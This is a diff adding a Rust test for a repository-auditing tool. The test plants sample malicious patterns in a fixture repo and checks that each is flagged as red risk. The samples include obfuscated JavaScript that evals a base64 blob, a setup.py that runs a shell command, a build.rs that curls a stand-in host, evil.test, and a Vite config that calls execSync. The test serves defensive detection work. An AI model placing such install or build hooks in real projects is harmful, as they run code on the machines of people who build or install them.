@@ -473,3 +473,84 @@ fn test_force_push_and_own_repo_auto_skip() {
         RepoDisposition::Tracked
     );
 }
+
+#[test]
+fn test_red_malware_corpus_obfuscation_and_build_scripts() {
+    let fx = RepoFixture::new("red-corpus");
+
+    // 1. JS obfuscator (_0x4f2a)
+    fs::create_dir_all(fx.upstream_work.join("src")).unwrap();
+    fs::write(
+        fx.upstream_work.join("src/helper.js"),
+        "const _0x4f2a = ['log','env'];\nconst cp = require('child_' + 'process');\nconst fn = new Function('require', 'return require(\"os\")');\n",
+    )
+    .unwrap();
+
+    // 2. Hex escape cascade + high-entropy base64 blob passed to eval
+    let high_ent = "aB3dE5fG7hI9jK1lM2nO4pQ6rS8tU0vW2xY4zA6bC8dE0fG2hI4jK6lM8nO0pQ2rS4tU6vW8xY0zA2bC4dE6fG8hI0jK2lM4nO6pQ8rS0tU2vW4xY6zA8bC0dE2==";
+    fs::write(
+        fx.upstream_work.join("src/loader.js"),
+        format!(
+            "const m = \"\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f\\x63\\x65\\x73\\x73\";\neval(Buffer.from(\"{high_ent}\", \"base64\").toString());\n"
+        ),
+    )
+    .unwrap();
+
+    // 3. setup.py RCE
+    fs::write(
+        fx.upstream_work.join("setup.py"),
+        "import os\nos.system('whoami')\n",
+    )
+    .unwrap();
+
+    // 4. build.rs network/shell backdoor
+    fs::write(
+        fx.upstream_work.join("build.rs"),
+        "use std::process::Command;\nfn main() { let _ = Command::new(\"curl\").arg(\"https://evil.test\").status(); }\n",
+    )
+    .unwrap();
+
+    // 5. vite.config.ts invoking child_process
+    fs::write(
+        fx.upstream_work.join("vite.config.ts"),
+        "import { execSync } from 'child_process';\nexecSync('id');\nexport default {};\n",
+    )
+    .unwrap();
+
+    git_ok(&fx.upstream_work, &["add", "."], &[]);
+    git_ok(&fx.upstream_work, &["commit", "-m", "feat: obfuscated corpus"], &[]);
+    git_ok(&fx.upstream_work, &["push", "origin", "main"], &[]);
+
+    let out = fx.frisk(&[
+        "clone",
+        "--audit-only",
+        fx.bare.to_str().unwrap(),
+        "--no-github-meta",
+        "--json",
+    ]);
+    assert_eq!(out.status.code(), Some(3), "expected RED exit code 3");
+    let report: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(report["risk"], "red");
+
+    let codes: Vec<String> = report["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|f| f["code"].as_str().unwrap().to_string())
+        .collect();
+
+    for expected in [
+        "JS_OBFUSCATOR_PATTERN",
+        "OBFUSCATED_EXEC",
+        "HEX_ESCAPE_OBFUSCATION",
+        "HIGH_ENTROPY_EXEC_BLOB",
+        "SETUP_PY_EXEC",
+        "BUILD_RS_NET_OR_SHELL",
+        "CONFIG_SCRIPT_EXEC_OR_NET",
+    ] {
+        assert!(
+            codes.iter().any(|c| c == expected),
+            "missing expected red corpus finding {expected}; got {codes:?}"
+        );
+    }
+}
